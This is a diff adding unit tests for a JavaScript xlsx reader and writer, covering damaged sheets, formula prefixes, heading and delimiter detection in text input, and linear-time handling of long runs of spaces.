+    assert.equal(res.sheets[0].used, "A1:A2", "row r=" + r + " follows row 1");
+    assert.equal(res.sheets[0].rows, 2);
+    assert.deepEqual(lines(res), ["1: 7", "2: 1"]);
+  }
+  // the last row that exists is still read, and rows after it have no place
+  const last = mini([{ name: "S", xml: "<row r=\"1048576\"><c><v>5</v></c></row><row><c><v>6</v></c></row><row r=\"3000000\"><c><v>8</v></c></row>" }]);
+  const res = readXlsx(last);
+  assert.equal(res.sheets[0].used, "A1048576");
+  assert.deepEqual(lines(res), ["1048576: 5"]);
+});
+
+test("a damaged sheet that was not asked for does not stop the one that was", T, () => {
+  const good = "<row r=\"1\"><c r=\"A1\"><v>1</v></c></row>";
+  const buf = mini([{ name: "Alpha", xml: good }, { name: "Beta", xml: "<row r=\"1\"><c r=\"A1\"><v>2</v></c></row>" }]);
+  // damage the second sheet: its CRC no longer matches, in the local header and in the directory
+  const bad = Buffer.from(buf);
+  const name = Buffer.from("xl/worksheets/sheet2.xml");
+  let patched = 0;
+  for (let i = 0; i + 46 + name.length <= bad.length; i++) {
+    if (bad.readUInt32LE(i) === 0x04034b50 && bad.subarray(i + 30, i + 30 + name.length).equals(name)) { bad.writeUInt32LE((bad.readUInt32LE(i + 14) ^ 0xdeadbeef) >>> 0, i + 14); patched++; }
+    if (bad.readUInt32LE(i) === 0x02014b50 && bad.subarray(i + 46, i + 46 + name.length).equals(name)) { bad.writeUInt32LE((bad.readUInt32LE(i + 16) ^ 0xdeadbeef) >>> 0, i + 16); patched++; }
+  }
+  assert.equal(patched, 2);
+  throwsX(() => readXlsx(bad, { sheet: "Beta" }), /damaged/);
+  const res = readXlsx(bad, { sheet: "Alpha" });
+  assert.deepEqual(lines(res), ["1: 1"]);
+  assert.deepEqual(res.sheets.map((s) => [s.name, s.used]), [["Alpha", "A1"], ["Beta", null]]);
+  assert.match(res.notes.join(" | "), /Sheet "Beta" could not be read \(its part is damaged or too large\)/);
+  // with nothing asked for both are read, and the damaged one is reported, not fatal when it is not chosen
+  const all = readXlsx(bad, { sheet: 1 });
+  assert.deepEqual(lines(all), ["1: 1"]);
+});
+
+test("formulas with commas survive the whole write tool path: text in, workbook out, text read back", T, () => {
+  const buf = buildXlsx("## Calc\nx,y,sum,label\n1,2,=SUM(A2,B2),=IF(C2>2,\"big\",\"small\")");
+  const back = readXlsx(buf);
+  assert.deepEqual(lines(back), ["1: x\ty\tsum\tlabel", "2: 1\t2\t=SUM(A2,B2)\t=IF(C2>2,\"big\",\"small\")"]);
+  assert.match(back.notes.join(" "), /2 formula cells have no saved result/);
+});
+
+test("parseSheetsText: a row that starts with '# ' is a row, a heading that holds no cell separator is a sheet", T, () => {
+  assert.deepEqual(parseSheetsText("Name,Score\n# of attempts,3\nBob,4"), { sheets: [{ name: "Sheet1", rows: [["Name", "Score"], ["# of attempts", 3], ["Bob", 4]] }] });
+  assert.deepEqual(parseSheetsText("# Samples,Count\nA,1").sheets[0].rows, [["# Samples", "Count"], ["A", 1]]);
+  assert.deepEqual(parseSheetsText("a\n# x\ty\nb").sheets[0].rows, [["a"], ["# x", "y"], ["b"]]);
+  assert.deepEqual(parseSheetsText("# One\na\n# Two\nb").sheets.map((s) => s.name), ["One", "Two"], "a single # with just a name is a heading");
+  assert.deepEqual(parseSheetsText("## Q1, 2026\na").sheets.map((s) => s.name), ["Q1, 2026"], "## is a heading whatever the name holds");
+  assert.deepEqual(parseSheetsText("## a,b\tc\nx").sheets.map((s) => s.name), ["a,b\tc"]);
+  assert.deepEqual(parseSheetsText("#1 item,3\nx").sheets[0].rows, [["#1 item", 3], ["x"]]);
+});
+
+test("parseSheetsText: a heading is found with the quote rules of the delimiter the sheet is read with", T, () => {
+  // a tab sheet: a comma and a quote in a cell do not open a quoted cell
+  const tab = parseSheetsText("a\tb, \"c\n## S2\nx\ty").sheets;
+  assert.deepEqual(tab.map((s) => s.name), ["Sheet1", "S2"]);
+  assert.deepEqual(tab[0].rows, [["a", "b, \"c"]]);
+  assert.deepEqual(tab[1].rows, [["x", "y"]]);
+  // the quote of a cell that really opens one still hides a heading, in either kind of sheet
+  assert.deepEqual(parseSheetsText("a\t\"b\n## not a sheet\nc\"\n## S2\nx").sheets.map((s) => s.name), ["Sheet1", "S2"]);
+  assert.deepEqual(parseSheetsText("a,\"b\n## not a sheet\nc\"\n## S2\nx").sheets.map((s) => s.name), ["Sheet1", "S2"]);
+  // a tab on a later line makes the whole sheet a tab sheet, as before
+  assert.deepEqual(parseSheetsText("a,b\nx\ty,z").sheets[0].rows, [["a,b"], ["x", "y,z"]]);
+  // each sheet has its own delimiter
+  const mixed = parseSheetsText("a,\"b, c\"\n## T\nx\ty, \"z\n## U\n1,2").sheets;
+  assert.deepEqual(mixed.map((s) => s.name), ["Sheet1", "T", "U"]);
+  assert.deepEqual(mixed.map((s) => s.rows), [[["a", "b, c"]], [["x", "y, \"z"]], [[1, 2]]]);
+});
+
 test("formulas are written as the file must spell them (checked in Excel)", T, () => {
-  const sheet = (f) => readZip(buildXlsx({ sheets: [{ name: "F", header: false, rows: [[{ formula: f }]] }] })).text("xl/worksheets/sheet1.xml").match(/<f>(.*?)<\/f>/)[1];
+  const sheet = (f) => readZip(buildXlsx({ sheets: [{ name: "F", header: false, rows: [[{ formula: f }]] }] })).text("xl/worksheets/sheet1.xml").match(/<f[^>]*>(.*?)<\/f>/)[1];
   assert.equal(sheet("XLOOKUP(2,A1:C1,A1:C1)"), "_xlfn.XLOOKUP(2,A1:C1,A1:C1)");
   assert.equal(sheet("xlookup(2,A1:C1,A1:C1)"), "_xlfn.xlookup(2,A1:C1,A1:C1)");
   assert.equal(sheet("_xlfn.IFS(A1,1)"), "_xlfn.IFS(A1,1)", "an existing prefix is kept");
   assert.equal(sheet("IFS(A1,1)+TEXTJOIN(\",\",TRUE,A1:A2)"), "_xlfn.IFS(A1,1)+_xlfn.TEXTJOIN(&quot;,&quot;,TRUE,A1:A2)");
-  assert.equal(sheet("FILTER(A1:A3,A1:A3&gt;1)").replace("&amp;gt;", ">"), "_xlfn._xlws.FILTER(A1:A3,A1:A3&amp;gt;1)".replace("&amp;gt;", ">"));
+  assert.equal(sheet("FILTER(A1:A3,A1:A3>1)"), "_xlfn._xlws.FILTER(A1:A3,A1:A3&gt;1)");
   assert.equal(sheet("SORT(A1:A3)"), "_xlfn._xlws.SORT(A1:A3)");
   assert.equal(sheet("SUM(A1:A3)+VLOOKUP(1,A1:B2,2,0)+IFERROR(1,2)+NETWORKDAYS.INTL(1,2)"), "SUM(A1:A3)+VLOOKUP(1,A1:B2,2,0)+IFERROR(1,2)+NETWORKDAYS.INTL(1,2)", "older functions stay as they are");
   assert.equal(sheet("\"IFS(\"&IFS(1,2)"), "&quot;IFS(&quot;&amp;_xlfn.IFS(1,2)", "text in quotes is not touched");
   assert.equal(sheet("'IFS(1)'!A1+IFS(1,2)"), "'IFS(1)'!A1+_xlfn.IFS(1,2)", "nor is a sheet name");
-  assert.equal(sheet("MyIFS(1)+Foo.IFS(1)+2IFS(1)"), "MyIFS(1)+Foo.IFS(1)+2IFS(1)", "a longer name is another name");
-  assert.equal(sheet("IFS (1,2)"), "_xlfn.IFS (1,2)");
+  assert.equal(sheet("MyIFS(1)+Foo.IFS(1)+a2IFS(1)"), "MyIFS(1)+Foo.IFS(1)+a2IFS(1)", "a longer name is another name");
+  // (2IFS(1) and IFS (1,2) are refused: Excel cannot open a file that holds either)
   // LET and LAMBDA name things, and Excel refuses a file where those names lack _xlpm.
   assert.equal(sheet("LET(x,2,x*A1)"), "_xlfn.LET(_xlpm.x,2,_xlpm.x*A1)");
   assert.equal(sheet("LET(a,1,b,a+1,a+b)"), "_xlfn.LET(_xlpm.a,1,_xlpm.b,_xlpm.a+1,_xlpm.a+_xlpm.b)");
@@ -1242,4 +1602,55 @@ test("damaged packages end in a result or an XlsxError, never anything else", T,
   }
   assert.ok(results > 300, "most damage to the XML still leaves something to read (" + results + ")");
   assert.ok(errors > 0);
+});
+
+// ---------- F073: a long run of spaces in a line is not read in quadratic time ----------
+
+test("a cell with 150,000 spaces in its middle is parsed in linear time; only spaces and tabs at its ends are trimmed (F073)", T, () => {
+  const nbsp = String.fromCharCode(0xa0);
+  const run = " ".repeat(150000);
+  const t0 = Date.now();
+  const r = parseSheetsText("a,b\nx" + run + "y , 2 ");
+  const ms = Date.now() - t0;
+  assert.ok(ms < 2000, "took " + ms + " ms");
+  assert.deepEqual(r.sheets[0].rows, [["a", "b"], ["x" + run + "y", 2]]);
+  // tabs at the ends of a cell of a tab-separated sheet are the separators, spaces are padding
+  assert.deepEqual(parseSheetsText("a\tb\tc\n x \t\t 2 ").sheets[0].rows, [["a", "b", "c"], ["x", null, 2]]);
+  // a no-break space is text, not padding: it is kept at the end of a cell
+  assert.deepEqual(parseSheetsText("a\nx" + nbsp + " \n" + nbsp + "y").sheets[0].rows, [["a"], ["x" + nbsp], [nbsp + "y"]]);
+});
+
+test("a line that is only # and 150,000 spaces is a row, read in linear time (F073)", T, () => {
+  const run = " ".repeat(150000);
+  const t0 = Date.now();
+  const one = parseSheetsText("a,b\n#" + run + "\n1,2");
+  const two = parseSheetsText("a,b\n## " + run + "\n1,2");
+  const ms = Date.now() - t0;
+  assert.ok(ms < 2000, "took " + ms + " ms");
+  assert.deepEqual(one.sheets.map((s) => s.name), ["Sheet1"]);
+  assert.deepEqual(one.sheets[0].rows, [["a", "b"], ["#"], [1, 2]]);
+  assert.deepEqual(two.sheets[0].rows, [["a", "b"], ["##"], [1, 2]]);
+});
+
+test("which lines are headings: the same as the pattern ^#{1,2}[ \\t]+(.*\\S)[ \\t]*$ with # alone needing no cell separator", T, () => {
+  const alphabet = ["#", "#", " ", " ", "\t", "a", "b", ",", String.fromCharCode(0xa0), String.fromCharCode(0x2028), "="];
+  let seed = 7;
+  const rnd = (n) => {
+    seed = (seed * 1103515245 + 12345) & 0x7fffffff;
+    return seed % n;
+  };
+  let headings = 0;
+  for (let i = 0; i < 4000; i++) {
+    let line = rnd(3) ? "#" : "";
+    for (let k = rnd(7); k > 0; k--) line += alphabet[rnd(alphabet.length)];
+    const m = /^(#{1,2})[ \t]+(.*\S)[ \t]*$/.exec(line);
+    const want = m && !(m[1] === "#" && /[,\t]/.test(m[2])) ? m[2] : null;
+    const r = parseSheetsText(line + "\nq");
+    if (want === null) assert.deepEqual(r.sheets.map((s) => s.name), ["Sheet1"], JSON.stringify(line));
+    else {
+      headings++;
+      assert.deepEqual(r.sheets.map((s) => s.name), [want], JSON.stringify(line));
+    }
+  }
+  assert.ok(headings > 100, "headings tried: " + headings);
 });
